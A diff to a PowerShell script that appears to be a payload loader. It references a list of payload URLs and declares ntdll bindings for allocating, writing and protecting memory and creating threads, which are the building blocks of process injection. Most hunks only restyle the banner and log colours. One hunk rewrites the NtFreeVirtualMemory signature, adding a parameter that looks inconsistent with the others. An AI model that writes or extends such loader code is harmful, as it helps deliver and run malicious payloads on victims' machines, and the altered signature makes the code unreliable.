@@ -14,12 +14,52 @@ $PayloadUrls = @(
 )
 
 $esc = [char]27
+
+$bannerGradient = @(
+    @(127, 182, 222),
+    @(160, 202, 235),
+    @(200, 226, 245),
+    @(255, 255, 255)
+)
+
+function Mix {
+    param([double]$T, [array]$Stops)
+
+    if ($T -lt 0) { $T = 0 } elseif ($T -gt 1) { $T = 1 }
+    $span  = $Stops.Count - 1
+    $pos   = $T * $span
+    $index = [Math]::Min([int][Math]::Floor($pos), $span - 1)
+    $frac  = $pos - $index
+    $from  = $Stops[$index]
+    $to    = $Stops[$index + 1]
+
+    @(
+        [int][Math]::Round($from[0] + ($to[0] - $from[0]) * $frac)
+        [int][Math]::Round($from[1] + ($to[1] - $from[1]) * $frac)
+        [int][Math]::Round($from[2] + ($to[2] - $from[2]) * $frac)
+    )
+}
+
+function Sgr {
+    param([double]$T)
+    $c = Mix $T $bannerGradient
+    $esc + '[38;2;' + $c[0] + ';' + $c[1] + ';' + $c[2] + 'm'
+}
+
+function Hex {
+    param([string]$H)
+    $esc + '[38;2;' +
+        [Convert]::ToInt32($H.Substring(1, 2), 16) + ';' +
+        [Convert]::ToInt32($H.Substring(3, 2), 16) + ';' +
+        [Convert]::ToInt32($H.Substring(5, 2), 16) + 'm'
+}
+
 $sgr = @{
     Reset     = $esc + '[0m'
-    Timestamp = $esc + '[38;2;137;96;115m'
-    Body      = $esc + '[38;2;148;114;173m'
-    Warn      = $esc + '[38;2;230;180;80m'
-    Error     = $esc + '[38;2;230;90;90m'
+    Timestamp = Sgr 0.15
+    Body      = Sgr 0.90
+    Warn      = Hex '#F0E0B0'
+    Error     = Hex '#F3AEB0'
 }
 
 $script:Ansi = $false
@@ -67,7 +107,7 @@ $bannerGlyphs = @{
 }
 $bannerSpec = @(
     '    2       20               2 '
-    '10021 10101 0201 0 10101 10101 0201'
+    '10012 1001 020 0 10012 1001 020'
     '2  10 2000  2  2 2  10 2  2  2 '
     ' 00 0  000  0  0  00 0 0  0  0'
 )
@@ -80,38 +120,15 @@ $banner = foreach ($line in $bannerSpec) {
 
 $bannerWidth = 0
 foreach ($line in $banner) { if ($line.Length -gt $bannerWidth) { $bannerWidth = $line.Length } }
-$bannerRows  = @($banner).Count
-$bannerLines = @(foreach ($line in $banner) { $line.PadRight($bannerWidth) })
+$bannerRows = @($banner).Count
 
 $bannerPad = 0
 try { $bannerPad = [Math]::Max(0, [int](([Console]::WindowWidth - $bannerWidth) / 2)) } catch { $bannerPad = 0 }
 
-$bannerGradient = @(
-    @(127, 182, 222),
-    @(160, 202, 235),
-    @(200, 226, 245),
-    @(255, 255, 255)
-)
+$bannerLines = @(foreach ($line in $banner) { (' ' * $bannerPad) + $line.PadRight($bannerWidth) })
+
 $arrowSweep = 12
 $script:LogSteps = 0
-
-function Mix {
-    param([double]$T, [array]$Stops)
-
-    if ($T -lt 0) { $T = 0 } elseif ($T -gt 1) { $T = 1 }
-    $span  = $Stops.Count - 1
-    $pos   = $T * $span
-    $index = [Math]::Min([int][Math]::Floor($pos), $span - 1)
-    $frac  = $pos - $index
-    $from  = $Stops[$index]
-    $to    = $Stops[$index + 1]
-
-    @(
-        [int][Math]::Round($from[0] + ($to[0] - $from[0]) * $frac)
-        [int][Math]::Round($from[1] + ($to[1] - $from[1]) * $frac)
-        [int][Math]::Round($from[2] + ($to[2] - $from[2]) * $frac)
-    )
-}
 
 function Grad {
     param([string]$Line, [int]$Row, [int]$Pad = 0)
@@ -133,14 +150,12 @@ function Grad {
     $text.ToString()
 }
 
-$bannerFrame = @(foreach ($line in $bannerLines) { (' ' * $bannerPad) + $line })
-
 Write-Host ''
 for ($row = 0; $row -lt $bannerRows; $row++) {
     if ($script:Ansi) {
-        Write-Host (Grad $bannerFrame[$row] $row $bannerPad)
+        Write-Host (Grad $bannerLines[$row] $row $bannerPad)
     } else {
-        Write-Host $bannerFrame[$row] -ForegroundColor Cyan
+        Write-Host $bannerLines[$row] -ForegroundColor Cyan
     }
 }
 Write-Host ''
@@ -168,13 +183,13 @@ function Log {
     }
 
     $colour = switch ($Type) {
-        'Success' { 'Green' }
+        'Success' { 'Cyan' }
         'Warn'    { 'Yellow' }
         'Error'   { 'Red' }
         default   { 'Gray' }
     }
     Write-Host "[$timestamp] " -NoNewline -ForegroundColor DarkGray
-    Write-Host '> ' -NoNewline -ForegroundColor Magenta
+    Write-Host '> ' -NoNewline -ForegroundColor Cyan
     Write-Host $Message -ForegroundColor $colour
 }
 
@@ -308,7 +323,7 @@ try {
     PI 'NtWriteVirtualMemory'    'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr],[Byte[]],[UIntPtr],[UIntPtr].MakeByRefType())
     PI 'NtAllocateVirtualMemory' 'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr],[IntPtr].MakeByRefType(),[UInt32],[UInt32])
     PI 'NtProtectVirtualMemory'  'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr].MakeByRefType(),[IntPtr],[IntPtr].MakeByRefType())
-    PI 'NtFreeVirtualMemory'     'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr].MakeByRefType(),[UInt32])
+    PI 'NtFreeVirtualMemory'     'ntdll.dll' ([Int32]) @([IntPtr],[IntPtr].MakeByRefType(),[IntPtr],[IntPtr].MakeByRefType(),[UInt32])
     PI 'NtCreateThreadEx'        'ntdll.dll' ([Int32]) @([IntPtr].MakeByRefType(),[UInt32],[IntPtr],[IntPtr],[IntPtr],[IntPtr],[UInt32],[IntPtr],[IntPtr],[IntPtr],[IntPtr])
     PI 'NtClose'                 'ntdll.dll' ([Int32]) @([IntPtr])
     PI 'NtWaitForSingleObject'   'ntdll.dll' ([Int32]) @([IntPtr],[Bool],[IntPtr])
